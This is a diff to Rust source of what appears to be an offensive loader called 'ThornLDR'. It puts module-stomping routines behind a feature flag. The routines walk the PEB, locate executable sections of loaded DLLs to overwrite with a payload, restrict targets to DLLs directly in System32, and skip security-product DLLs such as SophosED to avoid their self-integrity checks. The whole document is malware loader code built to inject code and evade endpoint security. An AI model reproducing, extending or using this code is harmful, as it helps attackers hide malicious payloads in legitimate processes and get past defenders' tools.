@@ -14,9 +14,13 @@
 //     +0x60  BaseDllName.Buffer      *const u16
 
 use core::arch::asm;
+
+#[cfg(feature = "module_stomp")]
 use crate::loader::{pe_num_sections, pe_first_section};
 
+#[cfg(feature = "module_stomp")]
 const SCN_MEM_EXECUTE: u32 = 0x2000_0000;
+#[cfg(feature = "module_stomp")]
 const SCN_MEM_READ:    u32 = 0x4000_0000;
 
 #[inline(always)]
@@ -27,6 +31,7 @@ unsafe fn get_peb() -> *mut u8 {
 }
 
 /// Size of the first RX section in `module_base`, or 0 if none.
+#[cfg(feature = "module_stomp")]
 unsafe fn find_rx_section_size(module_base: *const u8) -> u32 {
     for i in 0..pe_num_sections(module_base) {
         let sec   = pe_first_section(module_base).add(i as usize * 40);
@@ -39,6 +44,7 @@ unsafe fn find_rx_section_size(module_base: *const u8) -> u32 {
 }
 
 /// VirtualAddress of the first RX section in `module_base`, or 0 if none.
+#[cfg(feature = "module_stomp")]
 unsafe fn find_rx_section_rva(module_base: *const u8) -> u32 {
     for i in 0..pe_num_sections(module_base) {
         let sec   = pe_first_section(module_base).add(i as usize * 40);
@@ -50,6 +56,7 @@ unsafe fn find_rx_section_rva(module_base: *const u8) -> u32 {
     0
 }
 
+#[cfg(feature = "module_stomp")]
 /// Return true only if the DLL lives directly in System32 or SysWOW64.
 /// Security products install hook DLLs into subdirectories of System32
 /// (e.g. System32\SophosED\SophosED.dll) — those have self-integrity checks.
@@ -84,6 +91,7 @@ unsafe fn is_in_system32(
 }
 
 /// Case-insensitive UTF-16 vs ASCII comparison.
+#[cfg(feature = "module_stomp")]
 #[inline(always)]
 unsafe fn utf16_eq_ascii(buf: *const u16, ascii: &[u8]) -> bool {
     let n = ascii.len();
@@ -97,6 +105,7 @@ unsafe fn utf16_eq_ascii(buf: *const u16, ascii: &[u8]) -> bool {
     true
 }
 
+#[cfg(feature = "module_stomp")]
 /// DLLs that must never be stomped — actively called by the host process,
 /// called by ThornLDR itself, or security products with self-integrity checks.
 /// Overwriting any of these after they are in active use will crash the process.
@@ -131,6 +140,7 @@ unsafe fn is_denied(buf: *const u16, chars: usize) -> bool {
     }
 }
 
+#[cfg(feature = "module_stomp")]
 /// Walk the PEB and return the base address + RX section RVA of the first
 /// loaded DLL whose RX section is large enough to hold `size_of_image` bytes,
 /// that is not the current module and not on the deny list.
